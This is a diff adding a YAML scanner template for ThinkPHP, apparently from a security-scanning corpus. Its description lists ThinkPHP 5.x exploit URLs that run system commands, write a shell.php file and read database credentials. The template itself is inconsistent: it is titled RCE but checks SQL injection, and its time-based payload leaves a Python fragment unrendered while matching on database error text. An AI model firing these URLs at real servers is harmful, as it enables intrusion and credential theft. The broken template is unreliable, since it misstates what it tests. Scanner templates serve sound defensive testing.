@@ -1,0 +1,89 @@
+Id:
+VulnIde: 'vuln-Tss-0037-2'
+Name: 'thinkphp-RCE-POC'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/index.phps=/home/user/checkcode/'
+    Headers: |-
+      Content-Disposition: form-data; name="couponid"1') union select sleep('''+str(sleep_time)+''')#
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】官方公告:
+  1、
+
+  https://blog.thinkphp.cn/869075
+
+  2、
+
+  https://blog.thinkphp.cn/910675
+
+  POC：
+
+  thinkphp 5.0.22
+
+
+  1、http://192.168.1.1/thinkphp/public/s=.|think\config/get&name=database.username
+  2、http://192.168.1.1/thinkphp/public/s=.|think\config/get&name=database.password
+  3、http://url/to/thinkphp_5.0.22/s=index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=id
+  4、http://url/to/thinkphp_5.0.22/s=index/\think\app/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1
+
+  thinkphp 5
+
+
+  5、http://127.0.0.1/tp5/public/s=index/\think\View/display&content=%22%3C%3E%3Cphp%20phpinfo();%3E&data=1
+
+  thinkphp 5.0.21
+
+
+  6、http://localhost/thinkphp_5.0.21/s=index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=id
+  7、http://localhost/thinkphp_5.0.21/s=index/\think\app/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1
+
+  thinkphp 5.1.*
+
+
+  8、http://url/to/thinkphp5.1.29/s=index/\think\Request/input&filter=phpinfo&data=1
+  9、http://url/to/thinkphp5.1.29/s=index/\think\Request/input&filter=system&data=cmd
+  10、http://url/to/thinkphp5.1.29/s=index/\think\template\driver\file/write&cacheFile=shell.php&content=%3Cph
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-1541）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://127.0.0.1/tp5/public/s=index/\think\View/display&content=%22%3C%3E%3Cphp%20phpinfo('
+PocType: yaml
+PocNum: 1
+Hash: ""
